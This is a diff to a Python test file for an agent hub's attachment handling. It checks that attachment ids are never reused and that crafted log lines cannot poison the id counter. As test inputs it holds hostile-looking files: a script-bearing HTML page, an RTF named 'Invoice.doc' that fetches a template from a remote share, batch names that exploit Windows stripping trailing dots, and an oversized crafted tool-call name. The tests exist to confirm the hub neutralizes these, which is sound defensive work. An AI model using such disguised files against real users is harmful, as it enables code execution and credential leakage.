@@ -4,6 +4,7 @@ no live fleet."""
 import base64
 import hashlib
 import http.client
+import inspect
 import json
 import os
 import random
@@ -161,6 +162,15 @@ class Attachments(test_ui_api.OwnerAPI):
         body = self.command(recipient=recipient, attachments=attachments, **changes)
         code, receipt = self.request("/ui/messages", body)
         return code, receipt, body
+
+    def agent_file(self, name, data):
+        """An agent's file, sent up on the line of its attach_file (POST /attachment/file/<token>): its number."""
+        text, error = hub.call_tool("manager", "attach_file", {"name": name}, None)
+        self.assertFalse(error, text)
+        token = re.search(r'/attachment/file/([A-Za-z0-9_-]+)"', text).group(1)
+        code, said, _ = self.call("POST", f"/attachment/file/{token}", data)
+        self.assertEqual(code, 200, said)
+        return int(re.match(rb"A-(\d+) ", said).group(1))
 
     def task(self, owner="worker"):
         tid = hub.ins("INSERT INTO tasks(title,owner,state,attempt,created) VALUES(?,?,?,?,?)",
@@ -727,17 +737,10 @@ class Attachments(test_ui_api.OwnerAPI):
         text one (ATTACH_INERT: an allow list), else with ".txt" after it, without the dots and spaces that Windows
         drops. Content-Disposition and the bridge carry the same name, and text is served as text that no browser
         sniffs. A file that the owner sent up himself keeps its name."""
-        def agent_file(name, data):
-            text, error = hub.call_tool("manager", "attach_file", {"name": name}, None)
-            self.assertFalse(error, text)
-            token = re.search(r'/attachment/file/([A-Za-z0-9_-]+)"', text).group(1)
-            code, said, _ = self.call("POST", f"/attachment/file/{token}", data)
-            self.assertEqual(code, 200, said)
-            return int(re.match(rb"A-(\d+) ", said).group(1))
-        bat, notes = agent_file("fix.bat", b"@echo off\n"), agent_file("notes.md", b"# Notes\n")
-        page = agent_file("x.html", b"<script>fetch('/')</script>\n")     # a browser runs its script as a file:// page
+        bat, notes = self.agent_file("fix.bat", b"@echo off\n"), self.agent_file("notes.md", b"# Notes\n")
+        page = self.agent_file("x.html", b"<script>fetch('/')</script>\n")    # a browser runs it as a file:// page
         # an RTF file under a Word name: Word opens it and fetches its template from another computer
-        rtf = agent_file("Invoice.doc", b"{\\rtf1{\\*\\template \\\\host\\s\\t.dotm}}\n")
+        rtf = self.agent_file("Invoice.doc", b"{\\rtf1{\\*\\template \\\\host\\s\\t.dotm}}\n")
         text, error = hub.call_tool("manager", "message_owner", {"request_id": str(uuid.uuid4()), "text": "Files.",
                                                                  "files": [f"A-{bat}", f"A-{notes}", f"A-{page}",
                                                                            f"A-{rtf}"]}, None)
@@ -750,7 +753,7 @@ class Attachments(test_ui_api.OwnerAPI):
         # Windows drops the dots and spaces at the end of a name, and would run "run.BAT." or "...bat " as a batch file
         for given, kept in (("run.BAT.", "run.BAT.txt"), ("a" * 75 + ".bat tail", "a" * 75 + ".bat.txt")):
             self.assertEqual(hub.q1("SELECT name FROM attachments WHERE id=?",
-                                    (agent_file(given, b"echo hello\n"),))["name"], kept)
+                                    (self.agent_file(given, b"echo hello\n"),))["name"], kept)
         code, data, headers = self.call("GET", f"/ui/attachments/{bat}?db=test-generation")
         self.assertEqual((code, data), (200, b"@echo off\n"))
         self.assertEqual((headers["Content-Type"], headers["X-Content-Type-Options"], headers["Content-Disposition"]),
@@ -1141,6 +1144,10 @@ class Attachments(test_ui_api.OwnerAPI):
         return [r["what"] for r in hub.q("SELECT what FROM log WHERE what LIKE 'attachment sweep%' ORDER BY id")]
 
     def test_a_file_that_no_message_carries_goes_after_an_hour(self):
+        """An upload that no message took goes after an hour, and its number is never given again, neither to the
+        owner's next upload nor to an agent's next file (attach_file). Bug (the Windows coordinator's readers, 29
+        November 2026): SQLite gave the number of the deleted newest row to the next upload, so a late Send in agent
+        A's chat that named the old upload carried the owner's next file, staged in agent B's chat, to A."""
         one = self.upload(PNG, name="mockup.png")
         self.sweep()
         self.assertEqual((self.rows(), self.kept()), ([one["id"]], [one["sha256"] + ".png"]))
@@ -1152,6 +1159,56 @@ class Attachments(test_ui_api.OwnerAPI):
         self.assertEqual(self.swept(), ["attachment sweep: 1 rows gone, 1 files removed (0 no row named)"])
         self.assertNotIn(one["sha256"], self.swept()[0])     # counts only: never a name and never a hash
         self.assertNotIn("mockup.png", self.swept()[0])
+        # the owner stages another file for the other agent, and the late Send to the first agent names the old one
+        two = self.upload(JPEG, mime="image/jpeg", name="for-other.jpg")
+        self.assertGreater(two["id"], one["id"])
+        code, refused, _ = self.message([one["id"]], recipient="worker")
+        self.assertEqual((code, refused.get("error")), (404, "an attachment does not exist"))
+        self.assertIsNone(hub.q1("SELECT message FROM attachments WHERE id=?", (two["id"],))["message"])
+        self.assertEqual(self.message([two["id"]], recipient="other")[0], 200)
+        # the sweep takes the newest upload again, and an agent's file comes next: its own insert takes a higher number
+        three = self.upload(PNG, name="draft.png")
+        self.age(2 * 3600, three)
+        self.sweep()
+        self.assertEqual(self.rows(), [two["id"]])
+        self.assertGreater(self.agent_file("notes.md", b"# Notes\n"), three["id"])
+
+    def test_a_number_that_an_older_hub_set_free_is_never_given_again(self):
+        """Until 29 November 2026 a delete of the newest upload set its number free, so the sweep of an older hub can
+        leave an empty table whose next upload would get A-1 again, and a late Send that named the old A-1 would
+        carry the new file. At each start, before the hub answers, it reads the uploads' numbers in the lines of the
+        three inserts in its log, and the next upload gets a higher number. Each start reads the lines after the last
+        one that it read: an older release after a rollback writes such lines too. Bugs that it catches: an agent's
+        tool call named "attach_file A-<huge>: ..." (its log line starts with the name) sets the floor at SQLite's
+        highest id, and from then each insert of the owner, of the agents and of the chat apps fails; a line whose
+        number is above its own log id does the same; a start whose new lines hold no number writes the floor down
+        to 0, and the next upload gets the number of a deleted file again."""
+        self.assertEqual(self.rows(), [])
+        # an older hub's log: a line for each of its uploads, and many more lines
+        older = hub.q1("SELECT COALESCE(MAX(id), 0) m FROM log")["m"] + 100
+        hub.ins("INSERT INTO log(id,ts,agent,what) VALUES(?,?,?,?)", (older, hub.now(), "hub", "an older hub's line"))
+        made = []
+        for agent, line in (("hub", "chat file A-9 image/png 68 bytes from whatsapp-studio"),
+                            ("owner", "attachment A-20 image/png 72 bytes from founderizer-swift/1/test"),
+                            ("worker", "attach_file A-30: a PDF of 73 bytes")):
+            hub.log(agent, line)
+            hub.settle_attachment_numbers()         # the hub's start
+            made.append(self.upload())
+            self.assertGreater(made[-1]["id"], int(re.search(r"A-([0-9]+)", line).group(1)), line)
+        hub.settle_attachment_numbers()             # a start after them: the lines of those uploads are read
+        for one in made:
+            self.age(2 * 3600, one)
+        self.sweep()
+        self.assertEqual(self.rows(), [])
+        # an agent's tool call with a crafted name, and a line of a writer's form whose number is above its own id
+        crafted = f"attach_file A-{2 ** 63 - 1}: a PDF of 5 bytes"
+        self.assertTrue(hub.call_tool("worker", crafted, {}, None)[1])
+        self.assertIsNotNone(hub.q1("SELECT id FROM log WHERE what LIKE ?", (crafted + " refused: %",)))
+        hub.log("hub", "chat file A-1000000000 image/png 68 bytes from whatsapp-studio")
+        hub.settle_attachment_numbers()
+        self.assertEqual(self.upload()["id"], made[-1]["id"] + 1)
+        source = inspect.getsource(hub.main)        # each start, before the hub answers
+        self.assertLess(source.index("settle_attachment_numbers()"), source.index("hub_server(host, port, listener)"))
 
     def test_a_file_that_a_message_carries_waits_for_the_retention(self):
         one = self.upload(PNG, name="mockup.png")
